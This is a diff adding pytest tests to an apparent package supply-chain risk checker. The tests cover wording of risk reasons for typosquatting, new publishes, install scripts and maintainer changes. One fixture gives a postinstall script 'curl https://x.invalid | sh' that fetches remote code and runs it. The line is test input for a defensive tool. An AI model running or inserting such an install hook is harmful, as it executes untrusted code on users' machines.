@@ -47,3 +47,42 @@ def test_only_process_checks_still_hold_with_plain_words():
 def test_headline_still_wins():
     tier = tier_from_signals(_findings(), {"headline": "Feature file doubled: 260 entries, limit 200. Last good had 130."})
     assert tier["reason"].startswith("Feature file doubled")
+
+
+def _fixture_findings():
+    return [
+        Finding("preinstall-1", "high", "package was published less than 72 hours ago", "published age"),
+        Finding("preinstall-2", "high", "install-time script or native build step needs a person: postinstall", "install scripts"),
+        Finding("preinstall-3", "high", "lodahs is Damerau-Levenshtein 1 from lodash", "typosquat"),
+        Finding("preinstall-4", "high", "publisher changed from the previous release", "maintainer change"),
+    ]
+
+
+def test_spoken_reason_is_plain_sentences():
+    """Captions read as sentences: capital first letter, no 'needs a person: <name>' list."""
+    reason = tier_from_signals(_fixture_findings(), {})["reason"]
+    for sentence in [part.strip() for part in reason.split(".") if part.strip()]:
+        assert sentence[0].isupper(), sentence
+    assert "needs a person:" not in reason
+    from shipgate.risk import plain_sentence
+
+    assert plain_sentence("install-time script or native build step needs a person: postinstall") == "It runs code at install time (postinstall)"
+
+
+def test_install_script_names_are_not_repeated():
+    from shipgate.preinstall import check_install_scripts
+
+    check = check_install_scripts({"scripts": {"postinstall": "curl https://x.invalid | sh"}, "native_build": False})
+    assert check["reason"].count("postinstall") == 1
+
+
+def test_lookalike_name_leads_the_spoken_reason():
+    reason = tier_from_signals(_fixture_findings(), {})["reason"]
+    assert reason.startswith("The name lodahs is one typo away from lodash")
+
+
+def test_lookalike_wording_with_distance_in_brackets_is_plain():
+    from shipgate.risk import plain_sentence
+
+    text = "Name looks like lodash (lodahs is Damerau-Levenshtein 1 from lodash)."
+    assert plain_sentence(text) == "The name lodahs is one typo away from lodash"
